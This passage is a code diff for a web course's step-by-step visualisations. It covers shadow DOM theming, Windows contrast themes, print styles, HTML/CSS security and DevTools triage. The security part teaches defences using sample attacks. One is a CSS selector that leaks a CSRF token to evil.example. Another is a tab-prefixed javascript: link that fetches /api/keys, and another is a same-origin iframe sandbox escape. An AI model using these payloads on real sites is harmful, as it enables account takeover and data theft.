+                    stage: stackHTML(codeHTML(["<acme-alert hidden>Quota warning</acme-alert>"], { 0: "is-act" }), factRow("on screen", [{ t: "gone", c: "is-done" }])),
+                    note: "The attribute works again. Removing <code>hidden</code> brings the flex layout back.",
                 },
                 {
-                    stage: rowHTML("4. Shared Sheet Memory", [{ t: "shadowRoot.adoptedStyleSheets = [alertSheet] -> 1 parsed sheet for 1,000 alerts", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Guard <code>:host([hidden])</code>, theme via custom properties, expose curated <code>part</code> hooks, and share <code>adoptedStyleSheets</code>.",
+                    stage: codeHTML(sheet, { 1: "is-act" }),
+                    note: "The accent is read from <code>--alert-accent</code>, with amber <code>#f59e0b</code> as the default.",
+                },
+                {
+                    stage: stackHTML(codeHTML(["acme-alert { --alert-accent: #2dd4bf; }"], { 0: "is-done" }), factRow("left border", [{ t: "teal", c: "is-done" }])),
+                    note: "A consumer themes it from outside. The custom property inherits through the shadow boundary.",
+                },
+                {
+                    stage: codeHTML(['<div class="body"><slot name="title"></slot><slot></slot></div>', '<button part="dismiss" type="button">Close</button>'], { 1: "is-act" }),
+                    note: "Fix 2: publish the button with <code>part=\"dismiss\"</code>. The wrapper <code>div</code> stays private.",
+                },
+                {
+                    stage: stackHTML(codeHTML(["acme-alert::part(dismiss) { border-radius: 999px; }"], { 0: "is-done" }), factRow("button", [{ t: "rounded", c: "is-done" }])),
+                    note: "Consumers can now round exactly that button, without knowing the internal structure.",
+                },
+                {
+                    stage: factRow("1,000 alerts", [{ t: "adoptedStyleSheets", c: "is-act" }, { t: "1 parsed sheet", c: "is-done" }]),
+                    note: "All instances share one constructed stylesheet, so the rules are parsed once.",
+                },
+                {
+                    stage: factRow("contract", [{ t: "hidden works", c: "is-done" }, { t: "token theming", c: "is-done" }, { t: "::part hook", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Guard <code>:host([hidden])</code>, theme through custom properties and expose only chosen <code>part</code> names.",
                 },
             ]);
         },
     };
 
     VIZ["t40-forced-colors-print"] = {
-        title: "Resilience in forced-colors: active (Windows High Contrast) & @media print",
-        legend: [["lg-out", "stripped / invisible!"], ["lg-done", "lights up automatically!"]],
+        title: "Resilience in forced-colors: active (Windows Contrast Themes) & @media print",
+        legend: [["lg-out", "stripped / clipped"], ["lg-done", "survives"], ["lg-act", "current step"]],
         build() {
+            const head = ["author CSS", "normal theme", "forced colors"];
+            const data = [["outline:none + box-shadow", "glow", "INVISIBLE"], ["outline: 2px transparent", "glow only", "system ring"], ["card: background only", "subtle card", "INVISIBLE"], ["card: 1px transparent", "seamless", "visible border"]];
+            const table = (n, marks) => dataGridHTML([head, ...data.slice(0, n)], { "0,0": "is-head", "0,1": "is-head", "0,2": "is-head", ...marks });
+            const sheets = (marks, tags) => cellsHTML(["p1", "p2", "p3", "p4"], marks, tags);
             return trace([
                 {
-                    stage: dataGridHTML(
-                        [
-                            ["Author CSS Pattern", "Normal Dark Theme", "Windows High Contrast (forced-colors)"],
-                            ["outline: none + box-shadow ring", "Blue glow visible", "INVISIBLE! (box-shadow stripped!)"],
-                            ["outline: 2px solid transparent", "Hidden (glow shows)", "BRIGHT 2px SYSTEM FOCUS RING!"],
-                            ["Borderless #1e293b card", "Subtle surface step", "INVISIBLE! (merges into Canvas!)"],
-                            ["border: 1px solid transparent", "Seamless dark card", "CRISP 1px HIGH-CONTRAST BORDER!"],
-                        ],
-                        { "0,0": "is-head", "0,1": "is-head", "0,2": "is-head", "1,2": "is-act", "2,2": "is-done", "4,2": "is-done" }
-                    ),
-                    note: "In <code>forced-colors: active</code>, Windows strips <code>box-shadow</code> and custom <code>background-color</code> shades, while promoting <code>transparent</code> borders/outlines to high-contrast system colors!",
+                    stage: factRow("forced-colors: active", [{ t: "Canvas" }, { t: "CanvasText" }, { t: "Highlight" }, { t: "ButtonFace" }, { t: "GrayText" }]),
+                    note: "In a Windows contrast theme the browser replaces author colors with the user's <b>system colors</b> and removes <code>box-shadow</code>.",
                 },
                 {
-                    stage: rowHTML("System Color Keywords", [{ t: "Canvas / CanvasText / Highlight / HighlightText / GrayText", c: "is-done" }]),
-                    note: "Custom toggle thumbs and checked tracks map to <code>CanvasText</code> and <code>Highlight</code> so user-chosen yellow-on-black or green-on-black themes work automatically.",
+                    stage: table(1, { "1,2": "is-out" }),
+                    note: "A focus ring made of <code>box-shadow</code> with <code>outline: none</code> disappears completely. Keyboard users lose their place.",
                 },
                 {
-                    stage: rowHTML("@media print Unclip", [{ t: ".app-shell { display: block !important; block-size: auto !important; overflow: visible !important }", c: "is-done" }]),
-                    note: "Resetting <code>100dvh</code> + <code>overflow: hidden</code> shells in <code>@media print</code> prevents reports from truncating after Page 1!",
+                    stage: table(2, { "1,2": "is-out", "2,2": "is-done" }),
+                    note: "Write <code>outline: 2px solid transparent</code> instead. It is invisible normally, and the forced palette paints it in a system color.",
                 },
                 {
-                    stage: rowHTML("Clean Page Breaks", [{ t: "h1..h4 { break-after: avoid } + pre, figure, tr { break-inside: avoid }", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Transparent borders/outlines make High-Contrast resilience effortless, and <code>@media print</code> unclipping prevents 1-page PDF truncation.",
+                    stage: table(3, { "1,2": "is-out", "2,2": "is-done", "3,2": "is-out" }),
+                    note: "A card drawn only with <code>background-color</code> merges into the flat <code>Canvas</code> background.",
+                },
+                {
+                    stage: table(4, { "1,2": "is-out", "2,2": "is-done", "3,2": "is-out", "4,2": "is-done" }),
+                    note: "A <code>1px solid transparent</code> border gives the card a real edge that shows up only when needed.",
+                },
+                {
+                    stage: stackHTML(codeHTML([".app-shell { block-size: 100dvh; overflow: hidden; }"], { 0: "is-out" }), sheets({ 0: "is-done", 1: "is-out", 2: "is-out", 3: "is-out" }, { 0: "printed", 1: "cut", 2: "cut", 3: "cut" })),
+                    note: "Printing has its own trap. A fixed-height scrolling shell is one box of screen height, so only page 1 prints.",
+                },
+                {
+                    stage: stackHTML(codeHTML(["@media print {", "  .app-shell, main { display: block; block-size: auto !important;", "                     overflow: visible !important; }", "}"], { 1: "is-done", 2: "is-done" }), sheets({ 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" })),
+                    note: "Inside <code>@media print</code> return to normal block flow. All pages of the report now print.",
+                },
+                {
+                    stage: factRow("print styles", [{ t: "hide nav and buttons", c: "is-done" }, { t: "black on white", c: "is-done" }, { t: "@page { margin: 18mm }", c: "is-done" }]),
+                    note: "Remove screen chrome and switch dark themes to black ink on white paper.",
+                },
+                {
+                    stage: codeHTML(["h1, h2, h3, h4 { break-after: avoid; }", ".card, pre, figure, tr { break-inside: avoid; }"], { 0: "is-done", 1: "is-done" }),
+                    note: "These two rules keep a heading with its text, and stop cards, code blocks and table rows being cut across pages.",
+                },
+                {
+                    stage: factRow("test both", [{ t: "forced-colors emulation", c: "is-done" }, { t: "print preview", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Give controls transparent borders and outlines, unclip the layout for print, and check both modes before shipping.",
                 },
             ]);
         },
     };
 
     VIZ["q40-forced-colors-switch"] = {
-        title: "Custom Toggle Switch in Windows High Contrast Mode: Invisible vs System-Color Safe",
-        legend: [["lg-out", "black-on-black invisible"], ["lg-done", "crisp system borders & Highlight"]],
+        title: "Custom Toggle Switch in Windows Contrast Themes: Invisible vs System-Color Safe",
+        legend: [["lg-out", "invisible"], ["lg-done", "visible"], ["lg-act", "current step"]],
         options: [
             { value: "resilient", label: "Optimal: transparent Border/Outline + Highlight System Colors" },
             { value: "invisible", label: "Baseline Bug: Color-Only Track/Thumb + outline: none" },
         ],
         build(opt = "resilient") {
+            const sw = (title, track, ts, thumb, hs, ringState) => {
+                const boxes = [
+                    { x: 250, y: 36, w: 260, h: 70, label: "", state: ts },
+                    { x: thumb, y: 46, w: 90, h: 50, label: "thumb", state: hs },
+                ];
+                if (ringState) boxes.unshift({ x: 238, y: 26, w: 284, h: 90, label: "", state: ringState });
+                return stackHTML(layoutStageSVG(760, 138, title, boxes), factRow("shows", [{ t: track, c: ts === "n-out" ? "is-bad" : "is-done" }]));
+            };
             if (opt === "invisible") {
                 return trace([
                     {
-                        stage: rowHTML("Normal Theme", [{ t: ".track { bg: #334155 } .thumb { bg: #fff } :focus { outline:none; box-shadow:... }", c: "is-act" }]),
-                        note: "Looks sleek in normal dark mode, relying 100% on <code>background-color</code> and <code>box-shadow</code>.",
+                        stage: sw("normal theme, checked", "#2dd4bf, visible", "n-done", 410, "n-act"),
+                        note: "A custom switch: the track and thumb are drawn with <code>background-color</code> only. It looks fine in the normal theme.",
                     },
                     {
-                        stage: rowHTML("Enable Contrast Theme", [{ t: "OS forces track bg -> Canvas (black) AND thumb bg -> Canvas (black)!", c: "is-out" }]),
-                        note: "With zero borders, both track and thumb flatten into identical black <code>Canvas</code> pixels — switch vanishes completely!",
+                        stage: sw("normal theme, focused", "box-shadow glow", "n-done", 410, "n-act", "n-act"),
+                        note: "Focus is shown with <code>outline: none</code> and a <code>box-shadow</code> ring.",
                     },
                     {
-                        stage: rowHTML("Tab Focus & Toggle", [{ t: "box-shadow stripped + outline:none -> 0 focus ring & 0 checked indicator!", c: "is-out" }]),
-                        note: "Low-vision keyboard user sees neither where focus is nor whether Automatic Failover is ON or OFF!",
+                        stage: factRow("forced-colors: active", [{ t: "author backgrounds replaced", c: "is-bad" }, { t: "box-shadow removed", c: "is-bad" }]),
+                        note: "The user turns on a Windows contrast theme. The browser now overrides the styles the switch depends on.",
                     },
                     {
-                        stage: rowHTML("fix", [{ t: "Use border: 1px solid transparent, outline: 2px solid transparent, and Highlight", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never convey interactive control boundaries, state, or focus solely via <code>background-color</code> and <code>box-shadow</code>.",
+                        stage: sw("contrast theme: track", "Canvas = page background", "n-out", 410, "n-act"),
+                        note: "The track takes the <code>Canvas</code> color and has no border, so it vanishes into the page.",
+                    },
+                    {
+                        stage: sw("contrast theme: thumb too", "track and thumb: Canvas", "n-out", 410, "n-out"),
+                        note: "The thumb gets <code>Canvas</code> as well. Nothing is left of the switch.",
+                    },
+                    {
+                        stage: factRow("checked?", [{ t: "#2dd4bf gone", c: "is-bad" }, { t: "ON and OFF look the same", c: "is-bad" }]),
+                        note: "The state was shown by color and by the thumb position. Neither is visible any more.",
+                    },
+                    {
+                        stage: factRow("Tab key", [{ t: "box-shadow stripped", c: "is-bad" }, { t: "outline: none", c: "is-bad" }, { t: "no focus ring", c: "is-bad" }]),
+                        note: "A keyboard user cannot even see that the switch has focus.",
+                    },
+                    {
+                        stage: factRow("fix", [{ t: "transparent border", c: "is-done" }, { t: "transparent outline", c: "is-done" }, { t: "Highlight", c: "is-done" }]),
+                        note: "<b>Conclusion.</b> Never show the shape, state or focus of a control with <code>background-color</code> and <code>box-shadow</code> alone.",
                     },
                 ]);
             }
             return trace([
                 {
-                    stage: rowHTML("1. Structural Edges", [{ t: ".switch-track, .switch-thumb { border: 1px solid transparent }", c: "is-done" }]),
-                    note: "Step 1: Invisible in normal mode; automatically painted in crisp system foreground color under <code>forced-colors: active</code>!",
+                    stage: sw("normal theme, checked", "#0d9488, visible", "n-done", 410, "n-act"),
+                    note: "Keep the normal design and add edges and colors that survive a contrast theme.",
                 },
                 {
-                    stage: rowHTML("2. Resilient Focus", [{ t: "input:focus-visible + .switch-track { outline: 2px solid transparent; box-shadow: ... }", c: "is-done" }]),
-                    note: "Step 2: Normal users see the soft teal <code>box-shadow</code>; High-Contrast users get a sharp <code>2px</code> system focus ring!",
+                    stage: codeHTML([".switch-track, .switch-thumb {", "  border: 1px solid transparent;", "}"], { 1: "is-done" }),
+                    note: "Step 1: give track and thumb a transparent border. It changes nothing in the normal theme.",
                 },
                 {
-                    stage: rowHTML("3. Checked Semantics", [{ t: "@media (forced-colors: active) { checked track -> Highlight; thumb -> HighlightText }", c: "is-done" }]),
-                    note: "Step 3: Checked state fills with the user's chosen OS <code>Highlight</code> accent color.",
+                    stage: sw("contrast theme, unchecked", "system-color border", "n-idle", 260, "n-done"),
+                    note: "In a contrast theme those borders are painted, and the thumb is filled with <code>CanvasText</code>. Both shapes are visible.",
                 },
                 {
-                    stage: rowHTML("Verified", [{ t: "100% operable across Light, Dark, and all 4 Windows Contrast Themes", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Transparent structural borders and system color keywords make custom controls universally accessible.",
+                    stage: codeHTML(["@media (forced-colors: active) {", "  input:checked + .switch-track { background: Highlight; }", "  input:checked + .switch-track .switch-thumb { background: HighlightText; }", "}"], { 1: "is-act", 2: "is-act" }),
+                    note: "Step 2: express the checked state with the system pair <code>Highlight</code> and <code>HighlightText</code>.",
+                },
+                {
+                    stage: sw("contrast theme, checked", "Highlight", "n-done", 410, "n-idle"),
+                    note: "Checked: the thumb moves right and the track fills with the user's <code>Highlight</code> color.",
+                },
+                {
+                    stage: codeHTML(["input:focus-visible + .switch-track {", "  outline: 2px solid transparent;", "  box-shadow: 0 0 0 3px rgb(45 212 191 / 0.35);", "}"], { 1: "is-done", 2: "is-act" }),
+                    note: "Step 3: a transparent outline next to the <code>box-shadow</code>, never <code>outline: none</code>.",
+                },
+                {
+                    stage: sw("contrast theme, focused", "system focus ring", "n-done", 410, "n-idle", "n-act"),
+                    note: "On Tab the shadow is stripped but the outline is painted in a system color, so focus stays visible.",
+                },
+                {
+                    stage: factRow("check", [{ t: "shape", c: "is-done" }, { t: "state", c: "is-done" }, { t: "focus", c: "is-done" }, { t: "light, dark, contrast", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Transparent borders and outlines plus system color keywords keep a custom switch usable in every theme.",
                 },
             ]);
         },
@@ -4193,385 +4617,538 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["t41-css-security-privacy"] = {
         title: "HTML & CSS Security Boundaries: CSP, Sandbox Iframes & :visited Privacy",
-        legend: [["lg-out", "attack blocked!"], ["lg-done", "enforced browser defence"]],
+        legend: [["lg-act", "current step"], ["lg-out", "attack works"], ["lg-done", "browser defence"]],
         build() {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
+            const leak = [
+                "<input name=\"csrf\" value=\"a9f3\">",
+                "input[value^=\"a\"] ~ p { background: url(//evil.example/?c=a) }",
+                "input[value^=\"b\"] ~ p { background: url(//evil.example/?c=b) }",
+            ];
             return trace([
-                {
-                    stage: rowHTML("1. CSS Secret Exfil", [{ t: "Untrusted input[value^='a9'] { background: url(https://evil.example?c=a9) }", c: "is-out" }]),
-                    note: "Attack 1: Injected CSS attribute selectors can exfiltrate hidden DOM attribute values via outbound image requests with zero JS!",
-                },
-                {
-                    stage: rowHTML("CSP Dual Block", [{ t: "HTTP Header: style-src 'self' 'nonce-...'; img-src 'self'; -> BLOCKED!", c: "is-done" }]),
-                    note: "Defence 1: Nonce-locked <code>style-src</code> blocks unapproved styles, and strict <code>img-src 'self'</code> blocks outbound leak URLs.",
-                },
-                {
-                    stage: rowHTML("2. Clickjacking Block", [{ t: "HTTP Header (never <meta>!): frame-ancestors 'none' -> blocks opacity:0 iframe!", c: "is-done" }]),
-                    note: "Defence 2: HTTP <code>frame-ancestors 'none'</code> prevents malicious sites from framing your authenticated buttons invisibly.",
-                },
-                {
-                    stage: rowHTML("3. :visited Privacy", [{ t: "Only solid RGB colors allowed; getComputedStyle(a).color ALWAYS returns :link color!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Validate URLs via <code>new URL()</code> allowlists, avoid same-origin <code>allow-scripts allow-same-origin</code> sandboxes, and enforce CSP via HTTP headers.",
-                },
+                step("A profile page blocks every script with <code>script-src 'none'</code>, but lets users add their own <code>&lt;style&gt;</code>. The same page holds a secret token <code>a9f3</code> in an attribute.",
+                    codeHTML(leak, { 0: "is-act" }),
+                    factRow("JavaScript", [{ t: "blocked by CSP", c: "is-done" }])),
+                step("The attacker writes one rule per possible first letter. A hidden input paints nothing, so each rule styles the element after it. Only <code>value^=\"a\"</code> matches.",
+                    codeHTML(leak, { 1: "is-act", 2: "is-cmp" }),
+                    factRow("match", [{ t: "a: yes", c: "is-bad" }, { t: "b: no", c: "is-cmp" }])),
+                step("The matching rule loads an image from the attacker's server. That request tells them the first letter is <code>a</code>. More rules find the next letters, with zero JavaScript.",
+                    codeHTML(leak, { 1: "is-out" }),
+                    factRow("evil.example log", [{ t: "GET /?c=a", c: "is-bad" }, { t: "secret starts with a", c: "is-bad" }])),
+                step("Defence: <code>style-src 'self'</code> with no <code>'unsafe-inline'</code> rejects the injected <code>&lt;style&gt;</code>, and <code>img-src 'self'</code> blocks the request to another host.",
+                    codeHTML(["Content-Security-Policy:", "  style-src 'self' 'nonce-r4nd0m';", "  img-src 'self'"], { 1: "is-done", 2: "is-done" }),
+                    factRow("attack", [{ t: "rule refused", c: "is-done" }, { t: "request blocked", c: "is-done" }])),
+                step("A second attack is clickjacking. Your Delete Account page sits in an <code>opacity: 0</code> iframe on top of a fake prize button. The click goes to the invisible page.",
+                    panesHTML([
+                        { title: "What the user sees", items: [{ text: "Claim Free Prize", cls: "is-act" }] },
+                        { title: "What gets the click", items: [{ text: "Delete Account (opacity: 0)", cls: "is-out" }] },
+                    ])),
+                step("The header <code>frame-ancestors 'none'</code> stops the framing. It must be an HTTP header: the browser ignores it inside a <code>&lt;meta&gt;</code> tag.",
+                    factRow("HTTP header", [{ t: "frame-ancestors 'none'", c: "is-done" }]),
+                    factRow("meta tag", [{ t: "frame-ancestors ignored", c: "is-bad" }]),
+                    factRow("iframe", [{ t: "refused to load", c: "is-done" }])),
+                step("A third risk is history sniffing: a site adds many links and tries to read which ones are <code>:visited</code>. So <code>:visited</code> may change only colors, not images, opacity or size.",
+                    codeHTML(["a:visited { color: #c084fc }", "a:visited { background-image: url(x.png) }", "a:visited { opacity: 0.5; width: 200px }"], { 0: "is-done", 1: "is-out", 2: "is-out" })),
+                step("JavaScript cannot read the color either: <code>getComputedStyle(a).color</code> returns the unvisited <code>:link</code> color, while the user sees the visited one.",
+                    panesHTML([
+                        { title: "Screen (user)", items: [{ text: "link is purple (visited)", cls: "is-done" }] },
+                        { title: "getComputedStyle (script)", items: [{ text: "link is blue (:link)", cls: "is-cmp" }] },
+                    ])),
+                step("<b>Conclusion.</b> CSS and HTML can leak and trick without scripts. Send a strict CSP and <code>frame-ancestors</code> as HTTP headers, keep user CSS away from secret pages, and check URLs with an allowlist.",
+                    factRow("CSS leak", [{ t: "style-src + img-src", c: "is-done" }]),
+                    factRow("clickjacking", [{ t: "frame-ancestors 'none'", c: "is-done" }]),
+                    factRow("history", [{ t: ":visited limits", c: "is-done" }])),
             ]);
         },
     };
 
     VIZ["q41-security-defences"] = {
         title: "Defeating Two Account-Takeover Flaws: Obfuscated javascript: URL & Sandbox Escape",
-        legend: [["lg-out", "exploit succeeds!"], ["lg-done", "hardened allowlist & opaque sandbox"]],
+        legend: [["lg-act", "current step"], ["lg-out", "exploit works"], ["lg-done", "safe"]],
         options: [
             { value: "hardened", label: "Optimal: new URL() Allowlist + Opaque sandbox='' Iframe" },
             { value: "vulnerable", label: "Baseline Bug: startsWith('javascript:') + Same-Origin Sandbox" },
         ],
         build(opt = "hardened") {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
             if (opt === "vulnerable") {
+                const check = ["if (!url.startsWith(\"javascript:\"))", "  link.href = url;"];
+                const frame = "<iframe src=\"/preview/readme\" sandbox=\"allow-scripts allow-same-origin\">";
                 return trace([
-                    {
-                        stage: rowHTML("Exploit 1 Input", [{ t: "href = '\\tJavaScript:fetch(\"/api/keys\")'", c: "is-out" }]),
-                        note: "Attacker prepends a leading ASCII tab <code>\\t</code> and mixes uppercase <code>JavaScript:</code>.",
-                    },
-                    {
-                        stage: rowHTML("Blacklist Bypassed!", [{ t: "!href.startsWith('javascript:') === TRUE -> renders live XSS link!", c: "is-out" }]),
-                        note: "Naive string blacklist passes, while HTML5 URL parsing strips leading whitespace/tabs and executes JS on click!",
-                    },
-                    {
-                        stage: rowHTML("Exploit 2 Sandbox Escape", [{ t: "Same-origin <iframe sandbox='allow-scripts allow-same-origin'>", c: "is-out" }]),
-                        note: "Framed script runs <code>window.frameElement.removeAttribute('sandbox')</code> and reloads unsandboxed with full session access!",
-                    },
-                    {
-                        stage: rowHTML("verdict", [{ t: "Protocol blacklists and same-origin script+origin sandboxes are both broken", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Never blacklist bad protocols — allowlist <code>https:</code>/<code>http:</code> via <code>new URL()</code> and isolate preview origins.",
-                    },
+                    step("The page shows a user's website link after one text check, and shows the user's README in an iframe on the same origin.",
+                        codeHTML(check),
+                        codeHTML([frame])),
+                    step("The attacker saves a URL with a tab in front and mixed case: <code>\\tJavaScript:fetch('/api/keys')</code>.",
+                        factRow("url", [{ t: "\\tJavaScript:fetch('/api/keys')", c: "is-act" }]),
+                        codeHTML(check, { 0: "is-act" })),
+                    step("The string starts with a tab, not with <code>j</code>. So <code>startsWith</code> returns <code>false</code>, the check passes and the link is rendered.",
+                        factRow("startsWith", [{ t: "false", c: "is-bad" }]),
+                        codeHTML(check, { 1: "is-out" })),
+                    step("The browser's URL parser removes the leading tab and ignores case. A visitor clicks the link and the script runs with their session.",
+                        factRow("browser reads", [{ t: "javascript:fetch('/api/keys')", c: "is-bad" }]),
+                        factRow("on click", [{ t: "runs as the visitor", c: "is-bad" }])),
+                    step("Second flaw: the README frame has <code>allow-scripts</code> and <code>allow-same-origin</code>, and it comes from your own origin.",
+                        codeHTML([frame], { 0: "is-act" }),
+                        factRow("frame", [{ t: "scripts run", c: "is-act" }, { t: "same origin as app", c: "is-act" }])),
+                    step("Because the origins match, a script in the frame can reach its own <code>&lt;iframe&gt;</code> element and remove the <code>sandbox</code> attribute.",
+                        codeHTML(["window.frameElement.removeAttribute(\"sandbox\");", "location.reload();"], { 0: "is-out" })),
+                    step("The reload runs with no sandbox at all. The README script now has the full rights of your app.",
+                        factRow("sandbox", [{ t: "gone", c: "is-bad" }]),
+                        factRow("script can use", [{ t: "cookies sent", c: "is-bad" }, { t: "app DOM", c: "is-bad" }, { t: "API calls", c: "is-bad" }])),
+                    step("<b>Conclusion.</b> A text blacklist misses what the parser accepts, and scripts plus same origin cancels the sandbox. Both flaws give away the account.",
+                        factRow("flaw 1", [{ t: "blacklist bypassed", c: "is-bad" }]),
+                        factRow("flaw 2", [{ t: "sandbox removed", c: "is-bad" }])),
                 ]);
             }
+            const fn = ["const u = new URL(input);", "return u.protocol === \"https:\" || u.protocol === \"http:\"", "  ? u.href : \"#\";"];
             return trace([
-                {
-                    stage: rowHTML("1. WHATWG URL Parser", [{ t: "new URL('\\tJavaScript:alert(1)') -> protocol === 'javascript:'", c: "is-act" }]),
-                    note: "Step 1: Native <code>new URL()</code> normalizes control characters, whitespace, and casing identically to the browser navigation engine!",
-                },
-                {
-                    stage: rowHTML("2. Strict Allowlist", [{ t: "protocol in ['https:', 'http:'] ? parsed.href : '#' -> neutralized to '#'!", c: "is-done" }]),
-                    note: "Step 2: Anything outside <code>https:</code> or <code>http:</code> is rejected safely to <code>\"#\"</code>.",
-                },
-                {
-                    stage: rowHTML("3. Opaque Sandbox", [{ t: "<iframe sandbox='' srcdoc='...' referrerpolicy='no-referrer'>", c: "is-done" }]),
-                    note: "Step 3: Empty <code>sandbox=\"\"</code> assigns a unique opaque <code>null</code> origin and disables all script execution and form submission.",
-                },
-                {
-                    stage: rowHTML("4. HTTP Header CSP", [{ t: "Content-Security-Policy: frame-ancestors 'none'; base-uri 'self'", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Protocol allowlisting, opaque iframe sandboxing, and HTTP-header CSP close HTML/CSS injection and framing vectors.",
-                },
+                step("Goal: show a user's link and README without running their code. The hostile input is <code>\\tJavaScript:alert(1)</code>.",
+                    factRow("input", [{ t: "\\tJavaScript:alert(1)", c: "is-act" }]),
+                    codeHTML(fn)),
+                step("<code>new URL()</code> reads the text the same way the browser does when it navigates: the tab is removed and the protocol becomes lower case.",
+                    codeHTML(fn, { 0: "is-act" }),
+                    factRow("u.protocol", [{ t: "javascript:", c: "is-act" }])),
+                step("The allowlist accepts only <code>https:</code> and <code>http:</code>. <code>javascript:</code> is not on it, so the link becomes <code>#</code>.",
+                    codeHTML(fn, { 1: "is-act", 2: "is-done" }),
+                    factRow("href", [{ t: "#", c: "is-done" }])),
+                step("A normal address passes unchanged. An address that cannot be parsed throws, and the <code>catch</code> also returns <code>#</code>.",
+                    factRow("https://ada.example/cv", [{ t: "kept", c: "is-done" }]),
+                    factRow("not a url", [{ t: "throws, so #", c: "is-done" }])),
+                step("The README goes into <code>srcdoc</code> with an empty <code>sandbox</code> attribute. No flag is given back.",
+                    codeHTML(["<iframe title=\"README preview\"", "  srcdoc=\"...\"", "  sandbox=\"\"", "  referrerpolicy=\"no-referrer\"></iframe>"], { 2: "is-done" })),
+                step("With no flags, scripts and forms are off, popups are off, and the frame gets its own opaque origin.",
+                    factRow("scripts", [{ t: "blocked", c: "is-done" }]),
+                    factRow("forms, popups", [{ t: "blocked", c: "is-done" }]),
+                    factRow("origin", [{ t: "opaque: null", c: "is-done" }])),
+                step("So the escape fails twice: no script can run, and even a script could not touch a parent of another origin.",
+                    factRow("removeAttribute('sandbox')", [{ t: "never runs", c: "is-done" }]),
+                    factRow("parent cookies and DOM", [{ t: "unreachable", c: "is-done" }])),
+                step("<b>Conclusion.</b> Allow only known protocols through <code>new URL()</code>, and frame untrusted HTML with <code>sandbox=\"\"</code>. Add <code>frame-ancestors</code> and CSP headers as a second layer.",
+                    factRow("link", [{ t: "protocol allowlist", c: "is-done" }]),
+                    factRow("preview", [{ t: "sandbox with no flags", c: "is-done" }])),
             ]);
         },
     };
 
     VIZ["t42-devtools-diagnostics"] = {
         title: "60-Second DevTools Triage Workflow: Cascade, Overlays, :hov & Paint Flashing",
-        legend: [["lg-act", "inspecting signal"], ["lg-done", "root cause isolated"]],
+        legend: [["lg-act", "inspecting"], ["lg-out", "the problem"], ["lg-done", "cause found"]],
         build() {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
             return trace([
-                {
-                    stage: rowHTML("1. Crossed-Out Rule?", [{ t: "Elements -> Computed -> expand property -> check @layer, (A,B,C) & (i) badge!", c: "is-done" }]),
-                    note: "Triage 1: Computed tab ranks every competing rule top-to-bottom and explains inactive formatting-context rules via <code>(i)</code> tooltips.",
-                },
-                {
-                    stage: rowHTML("2. Track Misalignment?", [{ t: "Click [grid] / [subgrid] / [flex] / [container] DOM badges -> inspect track sizes", c: "is-done" }]),
-                    note: "Triage 2: Multi-overlay Layout view reveals <code>1fr</code> vs <code>minmax(0, 1fr)</code> blowouts and named line numbers on canvas.",
-                },
-                {
-                    stage: rowHTML("3. Vanishing Tooltip?", [{ t: "Styles :hov pins :hover/:focus-within (or press F8 in Sources to freeze JS blur!)", c: "is-done" }]),
-                    note: "Triage 3: Pin pseudo-classes in Styles or pause JS execution with <code>F8</code> to inspect ephemeral popovers effortlessly.",
-                },
-                {
-                    stage: rowHTML("4. Dropped Frames?", [{ t: "Rendering -> Paint flashing (0 green flashes on GPU transform!) + emulate forced-colors", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Computed cascade, persistent track overlays, <code>F8</code> freeze, Paint Flashing, and Rendering emulation eliminate CSS guesswork.",
-                },
+                step("A card looks wrong. Guessing with random <code>width: 100%</code> or <code>z-index: 999</code> wastes time. First name the symptom, then open the matching DevTools view.",
+                    factRow("symptoms", [{ t: "rule ignored", c: "is-act" }, { t: "columns off", c: "is-act" }, { t: "page scrolls sideways", c: "is-act" }, { t: "stutter", c: "is-act" }])),
+                step("Your <code>color</code> is crossed out. Open <code>Elements</code>, then <code>Computed</code>, and expand <code>color</code>: every competing rule is listed, winner first, with file, layer and specificity.",
+                    panesHTML([{ title: "Computed: color", items: [{ text: ".card h2 (unlayered) wins", cls: "is-done" }, { text: "@layer components .title", cls: "is-out" }] }])),
+                step("A property can also be dimmed with an info badge. Hover it: <code>width</code> has no effect on an element with <code>display: inline</code>.",
+                    codeHTML(["span.badge {", "  width: 240px;   /* inactive: inline */", "}"], { 1: "is-out" }),
+                    factRow("fix", [{ t: "display: inline-block", c: "is-done" }])),
+                step("Columns do not line up? Click the <code>grid</code> or <code>subgrid</code> badge on the element. The overlay draws line numbers, track sizes and gaps on the page.",
+                    factRow("badges", [{ t: "grid", c: "is-act" }, { t: "subgrid", c: "is-act" }, { t: "flex", c: "is-cmp" }]),
+                    factRow("overlay shows", [{ t: "lines 1 to -1", c: "is-done" }, { t: "1fr in px", c: "is-done" }, { t: "gap", c: "is-done" }])),
+                step("Page scrolls sideways? Ask the Console which element ends past the screen edge. At <code>390px</code> the hero orb ends at <code>442</code>.",
+                    codeHTML(["[...document.querySelectorAll(\"*\")].filter(el =>", "  el.getBoundingClientRect().right > document.documentElement.clientWidth)"]),
+                    factRow("result", [{ t: "div.hero-glow-orb +52px", c: "is-bad" }])),
+                step("A tooltip disappears when you move to DevTools. Use <code>:hov</code> in Styles to force <code>:hover</code> or <code>:focus-within</code>. If a script closes it, press <code>F8</code> to pause.",
+                    factRow(":hov", [{ t: ":hover forced", c: "is-act" }, { t: ":focus-within", c: "is-cmp" }]),
+                    factRow("tooltip", [{ t: "stays open", c: "is-done" }])),
+                step("Without changing your computer settings, the <code>Rendering</code> panel can emulate dark mode, reduced motion, forced colors and print.",
+                    factRow("emulate", [{ t: "prefers-color-scheme", c: "is-act" }, { t: "reduced motion", c: "is-act" }, { t: "forced-colors", c: "is-act" }, { t: "print", c: "is-act" }])),
+                step("Stutter? Turn on <code>Paint flashing</code>. Animating <code>left</code> flashes green on every frame. Animating <code>transform</code> shows no new flashes.",
+                    panesHTML([
